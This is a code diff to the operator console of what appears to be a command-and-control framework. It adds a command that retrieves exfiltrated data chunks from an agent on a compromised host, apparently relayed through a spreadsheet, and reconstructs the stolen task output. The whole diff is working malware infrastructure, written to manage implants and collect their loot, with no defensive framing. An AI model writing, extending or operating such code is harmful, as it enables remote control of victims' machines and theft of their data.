@@ -135,6 +135,8 @@ class CLIServer:
                 return self._cmd_get_stats()
             elif command == 'get_exfil_sessions':
                 return self._cmd_get_exfil_sessions(params.get('agent_id'))
+            elif command == 'get_task_result':
+                return self._cmd_get_task_result(params)
             else:
                 return {'success': False, 'error': f'Unknown command: {command}'}
         except Exception as e:
@@ -244,3 +246,44 @@ class CLIServer:
             'success': True,
             'sessions': sessions
         }
+
+    def _cmd_get_task_result(self, params: dict) -> dict:
+        """Get and reconstruct task result from exfiltration data"""
+        from server.agent_session import AgentSession
+        from server.file_reconstructor import FileReconstructor
+
+        agent_id = params['agent_id']
+        session_id = params['session_id']
+
+        # Get agent from DB
+        agent = self.db.get_agent(agent_id)
+        if not agent:
+            return {'success': False, 'error': 'Agent not found'}
+
+        # Create session to fetch exfil data
+        session = AgentSession(
+            agent_id=agent['agent_id'],
+            sheet_id=agent['sheet_id'],
+            hostname=agent['hostname'],
+            os_info=agent['os_info'],
+            first_seen=agent['first_seen']
+        )
+
+        try:
+            # Get exfil data for this session
+            exfil_data = session.get_exfil_data()
+            session_chunks = [c for c in exfil_data if c.get('Session_ID') == session_id]
+
+            if not session_chunks:
+                return {'success': False, 'error': 'No data found for session'}
+
+            # Reconstruct the result
+            reconstructor = FileReconstructor()
+            result_text = reconstructor.reconstruct_text(session_id, session_chunks)
+
+            return {
+                'success': True,
+                'result': result_text
+            }
+        except Exception as e:
+            return {'success': False, 'error': f'Failed to reconstruct result: {e}'}
